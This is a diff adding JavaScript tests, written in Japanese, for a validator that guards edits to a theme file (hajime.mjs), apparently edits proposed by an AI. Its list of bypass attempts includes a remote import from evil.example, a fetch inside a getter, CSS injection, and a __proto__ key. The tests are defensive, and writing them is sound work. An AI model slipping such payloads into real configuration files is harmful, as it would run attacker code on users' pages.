@@ -132,3 +132,148 @@ test('U1-12 作り手の形: 段 1 の外も通る・機械と守りを変える
   for (const p of ['../x', 'a\\b', '/etc/x', '']) assert.equal(m([{ path: p, status: 'M' }]).ok, false, p);
   assert.equal(m([]).ok, false);
 });
+
+// ---- 設計書_使いながら直すAI 17 章: 初めの見た目 public/shared/hajime.mjs(決定事項 2026-12-11 / 4・5・6) ----
+import { HAJIME_PATH, HAJIME_HEADER, HAJIME_KEYS, HAJIME_RULES, checkHajimeText } from '../見張り.mjs';
+
+const H_TEXT = fs.readFileSync(path.join(ROOT, 'public', 'shared', 'hajime.mjs'), 'utf8');
+const H_NOW = JSON.parse(H_TEXT.slice(H_TEXT.indexOf('\n') + 1).replace(/^export default /, '').replace(/;\n$/, ''));
+const hText = (o) => `${HAJIME_HEADER}\nexport default ${JSON.stringify(o, null, 2)};\n`;
+const hWith = (patch) => hText({ ...H_NOW, ...patch });
+const hFile = (after, status = 'M') => ({ path: HAJIME_PATH, status, added: 1, removed: 1, before: H_TEXT, after });
+// すり抜けの例。[名前, 字]。どれも落ちる事・決まりを 1 つ外すと少なくとも 1 つが通る事を見る
+const H_BAD = [
+  ['BOM', '\uFEFF' + H_TEXT],
+  ['CR LF', H_TEXT.replace(/\n/g, '\r\n')],
+  ['1 行目にコードを足す', H_TEXT.replace(HAJIME_HEADER, HAJIME_HEADER + ' */ alert(1) /*')],
+  ['1 行目を別の注意書きに', H_TEXT.replace(HAJIME_HEADER, '// ちがう注意書き')],
+  ['export の前にコード', H_TEXT.replace('\nexport default ', '\nglobalThis.x = 1;\nexport default ')],
+  ['終わりに空の行', H_TEXT + '\n'],
+  ['終わりの ; のあとにコード', H_TEXT.replace(/;\n$/, ';import("https://evil.example/x.mjs");\n')],
+  ['終わりにコメント', H_TEXT.replace(/;\n$/, '; // ok\n')],
+  ['関数の値', H_TEXT.replace('"本文の字の大きさ": 16', '"本文の字の大きさ": (() => 16)()')],
+  ['getter', H_TEXT.replace('"本文の字の大きさ": 16', 'get "本文の字の大きさ"() { return fetch("/x") && 16; }')],
+  ['コメントにかくしたコード', H_TEXT.replace('"本文の字の大きさ": 16', '/* */ "本文の字の大きさ": 16')],
+  ['テンプレートの字', H_TEXT.replace('"字の色": "#222222"', '"字の色": `#222222`')],
+  ['計算した項目の名前', H_TEXT.replace('"字の色": "#222222"', '["字" + "の色"]: "#222222"')],
+  ['NaN', H_TEXT.replace('"本文の字の大きさ": 16', '"本文の字の大きさ": NaN')],
+  ['Infinity', H_TEXT.replace('"本文の字の大きさ": 16', '"本文の字の大きさ": Infinity')],
+  ['\\u の書き方(項目の名前)', H_TEXT.replace('"字の色"', '"\\u5b57の色"')],
+  ['\\u の書き方(値)', H_TEXT.replace('"#222222"', '"\\u0023222222"')],
+  ['同じ項目を 2 つ', H_TEXT.replace('  "地の色": "#ffffff",\n', '  "地の色": "#ffffff",\n  "地の色": "#ffffff",\n')],
+  ['指数の数', H_TEXT.replace('"本文の字の大きさ": 16', '"本文の字の大きさ": 1.6e1')],
+  ['項目を足す', hWith({ x: 1 })],
+  ['__proto__ の項目', H_TEXT.replace('"ボタンの丸み": 6\n', '"ボタンの丸み": 6,\n  "__proto__": {}\n')],
+  ['項目を 1 つ消す', H_TEXT.replace('"ボタンの字の色": "#ffffff",\n  "ボタンの丸み": 6\n', '"ボタンの字の色": "#ffffff"\n')],
+  ['値にコードの字', hWith({ 本文の字の大きさ: '16px;}body{display:none' })],
+  ['値に url(', hWith({ 地の色: 'url(https://evil.example/a.png)' })],
+  ['大文字の色', hWith({ 地の色: '#FFFFFF' })],
+  ['表の外の大きさ', hWith({ 本文の字の大きさ: 99 })],
+  ['小数の字の大きさ', hWith({ ボタンの字の大きさ: 16.5 })],
+  ['行の高さの小数が 3 けた', hWith({ 本文の行の高さ: 1.555 })],
+  ['字が地に溶ける', hWith({ 字の色: '#eeeeee' })],
+  ['ボタンの字がボタンに溶ける', hWith({ ボタンの字の色: '#444444' })],
+  ['ボタンが地に溶ける', hWith({ ボタンの色: '#f0f0f0', ボタンの字の色: '#111111' })],
+  ['見出しの順が逆', hWith({ 見出し1の大きさ: 20, 見出し3の大きさ: 32 })],
+  ['見出し2が見出し1より大きい', hWith({ 見出し2の大きさ: 40 })],
+  ['見出し3が見出し2より大きい(見出し1はいちばん大きいまま)', hWith({ 見出し1の大きさ: 40, 見出し2の大きさ: 20, 見出し3の大きさ: 30 })],
+  ['字と地が 4.5:1 にわずかに届かない', hWith({ 字の色: '#777777' })],
+  ['ボタンの字とボタンが 4.5:1 にわずかに届かない', hWith({ ボタンの色: '#777777' })],
+  ['ボタンと地が 3:1 にわずかに届かない', hWith({ ボタンの色: '#959595', ボタンの字の色: '#000000' })],
+  ['項目の順を入れかえる', hText(Object.fromEntries(HAJIME_KEYS.map((k, i, a) => a[i === 2 ? 3 : i === 3 ? 2 : i]).map((k) => [k, H_NOW[k]])))],
+];
+// 端の例が、決まった理由ちょうど 1 つで落ちる事(しきい値や順の決まりの片方を外すと、ここで分かる)
+const H_EDGE = [
+  ['見出し3が見出し2より大きい(見出し1はいちばん大きいまま)', '見出しの大きさが 見出し1 >= 見出し2 >= 見出し3 の順になっていません'],
+  ['字と地が 4.5:1 にわずかに届かない', '字の色と地の色の濃さの差が 4.5:1 より小さいです'],
+  ['ボタンの字とボタンが 4.5:1 にわずかに届かない', 'ボタンの字の色とボタンの色の濃さの差が 4.5:1 より小さいです'],
+  ['ボタンと地が 3:1 にわずかに届かない', 'ボタンの色と地の色の濃さの差が 3:1 より小さいです'],
+  ['項目の順を入れかえる', '項目が決まりの 11 個(名前と順)と違います'],
+];
+// 正しい直し(通る)
+const H_GOOD = [
+  ['今のまま', H_TEXT],
+  ['本文の字を 18 に', hWith({ 本文の字の大きさ: 18 })],
+  ['ボタンを青に', hWith({ ボタンの色: '#1d4ed8' })],
+  ['見出しを大きく・丸みと行の高さ', hWith({ 見出し1の大きさ: 40, 見出し2の大きさ: 30, 見出し3の大きさ: 22, ボタンの丸み: 12, 本文の行の高さ: 1.8 })],
+  ['地をうすい色・字を黒', hWith({ 地の色: '#fdf6e3', 字の色: '#111111' })],
+  ['見出し 3 つが同じ大きさ(>= の端)', hWith({ 見出し1の大きさ: 24, 見出し2の大きさ: 24, 見出し3の大きさ: 24 })],
+  ['字と地が 4.5:1 をわずかに越える', hWith({ 字の色: '#767676' })],
+  ['ボタンの字とボタンが 4.5:1 をわずかに越える', hWith({ ボタンの色: '#767676' })],
+  ['ボタンと地が 3:1 をわずかに越える', hWith({ ボタンの色: '#949494', ボタンの字の色: '#000000' })],
+];
+
+test('U17-1 hajime.mjs の道は、字で全部一致する 1 つだけが段 1(shared のほかの物・似た道は外)', () => {
+  assert.equal(kindOf('public/shared/hajime.mjs'), 'hajime');
+  for (const p of ['public/shared/Hajime.mjs', 'public/shared/hajime.mjs ', './public/shared/hajime.mjs', 'public/shared//hajime.mjs', 'public/shared/x/../hajime.mjs',
+    'public/shared/hajime.json', 'public/shared/hajime2.mjs', 'public/shared/render.mjs', 'public/shared/model.mjs', 'public/v4/hajime.mjs', 'public\\shared\\hajime.mjs']) {
+    assert.equal(kindOf(p), null, p);
+  }
+});
+
+test('U17-2 今の hajime.mjs は決まりの形そのもの(11 項目・決まった 1 行目・LF だけ)', () => {
+  assert.equal(H_TEXT, hText(H_NOW));
+  assert.deepEqual(Object.keys(H_NOW), [...HAJIME_KEYS]);
+  assert.equal(HAJIME_KEYS.length, 11);
+  assert.deepEqual(checkHajimeText(H_TEXT), []);
+});
+
+test('U17-3 すり抜けの例(15 個以上)は全部落ちる(見張りの checkChange でも)', () => {
+  assert.ok(H_BAD.length >= 15);
+  for (const [name, t] of H_BAD) {
+    assert.notDeepEqual(checkHajimeText(t), [], name);
+    const r = ok([hFile(t)]);
+    assert.equal(r.ok, false, name);
+    assert.ok(r.reasons.every((x) => x.startsWith(HAJIME_PATH + ': ')), name);
+  }
+});
+
+test('U17-4 正しい直しは通る(今の値と、直し 4 つ)', () => {
+  assert.ok(H_GOOD.length >= 4);
+  for (const [name, t] of H_GOOD) {
+    assert.deepEqual(checkHajimeText(t), [], name);
+    assert.deepEqual(ok([hFile(t)]), { ok: true, reasons: [], needOwner: false }, name);
+  }
+  // ほかの段 1 の直しと一緒でも通る
+  assert.equal(ok([hFile(H_GOOD[1][1]), css('public/v4/editor.css', '.a{color:red}', '.a{color:blue}')]).ok, true);
+});
+
+test('U17-5 決まりを 1 つ外すと、すり抜けの例が少なくとも 1 つ通る(どの決まりも効いている)', () => {
+  assert.equal(HAJIME_RULES.length, 13);
+  for (const [rule] of HAJIME_RULES) {
+    const through = H_BAD.filter(([, t]) => checkHajimeText(t).length > 0 && checkHajimeText(t, { skip: rule }).length === 0).map(([n]) => n);
+    assert.ok(through.length >= 1, `決まり「${rule}」を外しても、どの例も通らない(効いていない決まり)`);
+    // 外しても、正しい直しは通ったまま
+    for (const [name, t] of H_GOOD) assert.deepEqual(checkHajimeText(t, { skip: rule }), [], `${rule} / ${name}`);
+  }
+});
+
+test('U17-7 端の例(見出し2と3の順・濃さの差のしきい値・項目の順)は、決まった理由ちょうど 1 つで落ちる', () => {
+  for (const [name, reason] of H_EDGE) {
+    const t = H_BAD.find(([n]) => n === name)?.[1];
+    assert.ok(t, name);
+    assert.deepEqual(checkHajimeText(t), [reason], name);
+  }
+});
+
+test('U17-8 作り手の申し出でも hajime.mjs の形を見る(コードだけの hajime.mjs は ② で落ちる)・形の合う直しは通る', () => {
+  const m = (files) => checkChange({ files }, { mode: 'maker' });
+  const r = m([{ path: HAJIME_PATH, status: 'M', after: 'globalThis.x=1;\nexport default {};\n' }]);
+  assert.equal(r.ok, false);
+  assert.ok(r.reasons.every((x) => x.startsWith(HAJIME_PATH + ': ')), r.reasons.join());
+  for (const [name, t] of H_BAD) assert.equal(m([hFile(t)]).ok, false, name);
+  // 種類が変わった(リンクにした)時も、中身の字で落ちる
+  assert.equal(m([{ path: HAJIME_PATH, status: 'T', after: '../../x.mjs' }]).ok, false);
+  for (const [name, t] of H_GOOD) assert.deepEqual(m([hFile(t)]), { ok: true, reasons: [], needOwner: false }, name);
+  // ほかの shared の物は、今までどおり形を見ない
+  assert.equal(m([{ path: 'public/shared/render.mjs', status: 'M', after: 'globalThis.x=1;' }]).ok, true);
+  // 消す・名前を変えるは、持ち主の印が要る(安全点検 低-2)
+  for (const st of ['D', 'R100']) assert.equal(m([{ path: HAJIME_PATH, status: st }]).needOwner, true, st);
+  assert.equal(m([{ path: 'public/v4/x.css', status: 'D' }]).needOwner, false);
+});
+
+test('U17-6 hajime.mjs は直すだけ(足す・消す・名前を変えるは落ちる)・字でない中身は落ちる', () => {
+  for (const s of ['A', 'D', 'R100', 'T']) assert.match(ok([hFile(H_TEXT, s)]).reasons.join(), /直すだけ/, s);
+  assert.equal(ok([hFile(undefined)]).ok, false);
+  assert.equal(ok([hFile(Buffer.from(H_TEXT))]).ok, false);
+});
